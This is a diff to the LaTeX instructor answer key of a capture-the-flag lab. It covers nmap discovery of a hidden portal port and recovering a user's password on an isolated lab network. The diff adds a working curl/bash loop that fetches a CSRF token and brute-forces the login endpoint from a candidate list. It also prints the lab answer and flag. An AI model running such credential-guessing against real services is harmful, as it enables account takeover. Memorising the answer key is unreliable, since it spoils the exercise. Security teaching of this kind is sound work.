@@ -21,6 +21,11 @@
 \definecolor{sualine}{HTML}{D5DBE0}
 \definecolor{suasoft}{HTML}{F3F6F8}
 
+% Shaded, verbatim command / answer-key blocks (multi-line shell)
+\usepackage{listings}
+\lstdefinestyle{g07sh}{basicstyle=\ttfamily\small,backgroundcolor=\color{suasoft},frame=single,rulecolor=\color{sualine},framesep=5pt,xleftmargin=6pt,breaklines=true,columns=fullflexible,keepspaces=true,showstringspaces=false,aboveskip=6pt,belowskip=4pt,literate={~}{{\textasciitilde}}1}
+\lstnewenvironment{shbox}{\lstset{style=g07sh}}{}
+
 \titleformat{\section}{\normalfont\large\bfseries\color{suared}}{\thesection}{0.6em}{}
 \titleformat{\subsection}{\normalfont\bfseries}{}{0em}{}
 \titlespacing{\section}{0pt}{14pt}{4pt}
@@ -83,8 +88,9 @@ flags are registered per student by \cmd{target/scripts/06-ctf-flags.py}.
 \begin{itemize}[leftmargin=1.4em,itemsep=1pt,topsep=2pt]
   \item The target image seeds the customer accounts (\cmd{alice} \ldots{}
         \cmd{emma}); \cmd{alice}'s password is an entry in the candidate list.
-  \item \cmd{build-all.sh run} has delivered \cmd{crack\_login.sh},
-        \cmd{candidate-passwords.txt} and this exercise's PDF to the Kali desktop.
+  \item \cmd{build-all.sh run} has delivered \cmd{candidate-passwords.txt} and
+        this exercise's PDF to the Kali desktop --- no cracker script; the student
+        writes their own.
   \item The student is on Kali, on the isolated network \cmd{10.10.10.0/24}.
 \end{itemize}
 
@@ -108,11 +114,17 @@ in CIDR form is the capture.
 \section{Discover hosts and open ports}
 
 \cmdbox{nmap -sn 10.10.10.0/24}
-\cmdbox{nmap -sV 10.10.10.10}
+\cmdbox{nmap -p- 10.10.10.10}
+\cmdbox{nmap -sV -p 8077,8080 10.10.10.10}
 
 Host discovery answers for the host bridge (\cmd{10.10.10.1}), the target
-(\cmd{10.10.10.10}) and Kali itself. The service scan of the target shows the two
-student-facing web services:
+(\cmd{10.10.10.10}) and Kali itself.
+
+\textbf{The pitfall students must get past:} the portal listens on \cmd{8077},
+which is \emph{not} in \cmd{nmap}'s default top-1000 ports, so a plain
+\cmd{nmap 10.10.10.10} or \cmd{nmap -sV 10.10.10.10} shows only \cmd{22/tcp} and
+\cmd{8080/tcp} --- the portal stays invisible until they scan all ports with
+\cmd{-p-}. The full scan reveals the two student-facing web services:
 
 \begin{description}[leftmargin=2.4em,style=nextline,itemsep=1pt,topsep=2pt]
   \item[\cmd{8077/tcp}] the Werkblick support portal (HTTP).
@@ -123,7 +135,7 @@ The internal services (Ollama, ChromaDB) are bound to localhost on the target an
 do not appear. Confirm the exact port list against the live scan; any additional
 open port is a legitimate bonus finding.
 
-\figplaceholder{nmap -sV of 10.10.10.10 showing 8077 and 8080.}
+\figplaceholder{nmap -p- of 10.10.10.10 revealing 8077 (and 8080); a default scan misses 8077.}
 \figcap{2}{Open ports and services on the target.}
 
 \award{\cmd{8077} \quad and \quad \cmd{8080}}
@@ -140,20 +152,41 @@ password. No flag for this step --- it is a check.
 % ---------------- 5 ----------------
 \section{Recover alice's password}
 
-\cmdbox{cd \textasciitilde{}/Desktop/attacks \&\& ./crack\_login.sh alice}
+No cracker is shipped to the desktop --- the student automates the attack
+themselves. One sign-in attempt is two requests: GET \cmd{/support} for a fresh
+\cmd{csrf} token (keeping the session cookie), then POST \cmd{alice} with a
+candidate password to \cmd{/support/api/login}, carrying that token in an
+\cmd{X-CSRF-Token} header. A wrong password returns HTTP 401, the correct one 200.
 
-The script fetches a fresh CSRF token and tries each password in
-\cmd{candidate-passwords.txt} against \cmd{/support/api/login} until one returns
-HTTP 200, then prints the account and the recovered password. With the bundled
-list it succeeds on \cmd{Alice-Lab-2026!}, alice's password.
+The complete working attack (answer key --- instructor only):
+
+\begin{shbox}
+# the token only rotates on success, so fetch it once and reuse it
+tok=$(curl -s -c /tmp/j http://10.10.10.10:8077/support \
+      | grep -oP '(?<=name="csrf" content=")[^"]+')
+while read -r pw; do
+  code=$(curl -s -o /dev/null -w '%{http_code}' -b /tmp/j \
+         -X POST http://10.10.10.10:8077/support/api/login \
+         -H "X-CSRF-Token: $tok" -H 'Content-Type: application/json' \
+         --data "{\"name\":\"alice\",\"password\":\"$pw\"}")
+  echo "$code  $pw"
+  [ "$code" = 200 ] && { echo "==> alice: $pw"; break; }
+done < ~/Desktop/attacks/candidate-passwords.txt
+\end{shbox}
+
+This prints \cmd{401} for every wrong candidate and \cmd{200} for
+\cmd{Alice-Lab-2026!}, alice's password. The packaged reference
+\cmd{target/attacks/crack\_login.sh alice} does the same thing; any student loop in
+shell or Python that reproduces the token-then-POST sequence reaches the same
+result --- grade the method, not the exact tool.
 
 \rednote{alice's password is \cmd{Alice-Lab-2026!}, an entry in
 \cmd{candidate-passwords.txt}. The student does not see it in their own sheet; it
 appears live in the command output / the screenshot below. The login accepts that
 password and rejects any other.}
 
-\figplaceholder{crack\_login.sh reporting ``cracked after N tries'' with the password.}
-\figcap{3}{alice's password recovered from the candidate list.}
+\figplaceholder{The student's loop reporting the password that returned HTTP 200.}
+\figcap{3}{alice's password recovered by the student's own login-cracking loop.}
 
 \award{\cmd{Alice-Lab-2026!}}
 
